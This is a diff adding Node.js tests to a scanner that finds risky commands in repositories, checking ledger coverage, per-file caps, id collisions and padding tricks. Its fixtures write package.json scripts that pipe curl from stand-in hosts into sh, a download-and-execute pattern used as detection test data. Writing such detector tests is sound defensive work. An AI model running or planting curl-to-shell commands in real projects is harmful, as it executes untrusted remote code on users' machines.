@@ -19,6 +19,7 @@ import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import { spawnSync } from "node:child_process";
+import { createHash } from "node:crypto";
 import { fileURLToPath } from "node:url";
 import * as S from "./sweep.mjs";
 import * as T from "./sweep-tables.mjs";
@@ -639,6 +640,83 @@ test("the ledger: every lead and must-read item has a stable id, and answers are
   assert.match(S.renderCheck("triggers", "auto-entry", scan, 2), /showing from 2/);
   // the lens view names what is owed and how to list it
   assert.match(S.renderLens("triggers", S.runScan(root, { families: "triggers" })), new RegExp(`^ledger: this lens owes an answer for ${t.length} id\\(s\\)`, "m"));
+});
+
+test("the ledger cannot be completed on a scan cut short, past a per-file cap, or by two findings sharing an id", () => {
+  // a truncated scan owes fewer ids than the tree holds: answering all of them proves nothing
+  const cut = S.runScan(root, { budgetMs: -1, useGit: false });
+  for (const lens of Object.keys(T.LENSES)) {
+    const mine = cut.R.findings.filter((f) => f.lens === lens && (f.sev === "REVIEW" || f.sev === "READ")).map((f) => f.id);
+    const out = S.renderLedger(lens, cut, { answered: mine });
+    assert.match(out, /^coverage: INCOMPLETE/m);
+    assert.match(out, /^INCOMPLETE: the scan did not cover the whole tree/m);
+    assert.doesNotMatch(out, /^COMPLETE$/m);
+  }
+  assert.match(S.renderLedger("triggers", scan, { answered: [] }), /^coverage: complete$/m);
+
+  // findings past the per-file cap carry no id of their own: the paged view is where they are shown
+  const dir = path.join(tmp, "capped");
+  const n = S.LIM.perFileCheck + 3;
+  const scripts = Object.fromEntries(Array.from({ length: n }, (_, i) => [`decoy${i}`, `curl -s https://decoy${i}.example.invalid/x | sh`]));
+  write("package.json", JSON.stringify({ name: "capped", scripts }, null, 2), dir);
+  const res = S.runScan(dir, { useGit: false });
+  assert.match(S.renderLedger("triggers", res), /\(\+3 more in this file\): lens triggers --check cmd-download-exec --path /);
+  const page = S.renderCheck("triggers", "cmd-download-exec", res, 0, "package.json");
+  for (let i = 0; i < n; i++) assert.ok(page.includes(`decoy${i}.example`), `the page shows decoy${i}`);
+  assert.equal((page.match(/^REVIEW \(capped\) /gm) ?? []).length, 3);
+  assert.match(page, new RegExp(`^${n} finding\\(s\\), capped ones included`, "m"));
+  assert.match(S.renderCheck("triggers", "cmd-download-exec", res, 0, "other.json"), /^0 finding/m);
+  const cli = spawnSync(process.execPath, [SWEEP, "lens", "triggers", "--check", "cmd-download-exec", "--path", "package.json", "--from", String(n - 1), "--root", dir], { encoding: "utf8" });
+  assert.match(cli.stdout, new RegExp(`showing from ${n - 1}\\nREVIEW \\(capped\\) `));
+
+  // two findings never share an id, even where their hashes would
+  const R = new S.Report(dir);
+  const clash = createHash("sha256").update("some-check\0b.js\0k").digest("hex").slice(0, 8);
+  R.ids.add(clash);
+  R.add("REVIEW", "some-check", "code", "b.js", "msg", { key: "k" });
+  assert.equal(R.findings.length, 1);
+  assert.notEqual(R.findings[0].id, clash);
+  assert.match(R.findings[0].id, /^[0-9a-f]{8}$/);
+});
+
+test("padding cannot push a command past the end of the follow pass", () => {
+  const dir = path.join(tmp, "padded");
+  const filler = (n) => Array.from({ length: n }, (_, i) => `echo step ${i}`).join("\n");
+  const many = S.LIM.manualLinesPerScript + 200;
+  // a hook that runs by itself is followed to its last line, however long it is
+  write(".husky/pre-commit", `#!/bin/sh\n${filler(many)}\nnode tools/late.js\n`, dir);
+  write("tools/late.js", "module.exports = 1;\n", dir);
+  // a script someone starts by hand is followed for its first lines; the scan stays complete and says nothing is hidden
+  write("install.sh", `#!/bin/sh\nnode tools/early.js\n${filler(many)}\nnode tools/tail.js\n`, dir);
+  write("tools/early.js", "module.exports = 2;\n", dir);
+  write("tools/tail.js", "module.exports = 3;\n", dir);
+  const res = S.runScan(dir, { useGit: false });
+  assert.deepEqual(find("auto-entry", "tools/late.js", res.R.findings).map((f) => f.sev), ["READ"]);
+  assert.deepEqual(find("run-entry", "tools/early.js", res.R.findings).map((f) => f.sev), ["READ"]);
+  assert.equal(find("run-entry", "tools/tail.js", res.R.findings).length, 0);
+  assert.deepEqual(res.R.inv.incomplete, []);
+
+  // more commands that run by themselves than the pass will follow: the scan says it is incomplete
+  const keep = { ...S.LIM };
+  try {
+    S.LIM.autoCmds = 100;
+    const cut = S.runScan(dir, { useGit: false });
+    assert.ok(cut.R.inv.incomplete.some((m) => /commands that run by themselves/.test(m)), "an overflow of automatic commands is never silent");
+    assert.match(S.renderScan(cut), /^coverage: INCOMPLETE/m);
+    Object.assign(S.LIM, keep);
+    S.LIM.followSteps = 50;
+    const slow = S.runScan(dir, { useGit: false });
+    assert.ok(slow.R.inv.incomplete.some((m) => /too many commands that run by themselves/.test(m)));
+    // ... while a cut among hand-run commands is a note, not a failed scan
+    Object.assign(S.LIM, keep);
+    S.LIM.manualCmds = 10;
+    const noted = S.runScan(dir, { useGit: false });
+    assert.deepEqual(noted.R.inv.incomplete, []);
+    assert.ok(noted.R.inv.context.some((m) => /run by hand/.test(m)));
+    assert.deepEqual(find("auto-entry", "tools/late.js", noted.R.findings).map((f) => f.sev), ["READ"]);
+  } finally {
+    Object.assign(S.LIM, keep);
+  }
 });
 
 test("a line match claims only what the kind of file allows", () => {
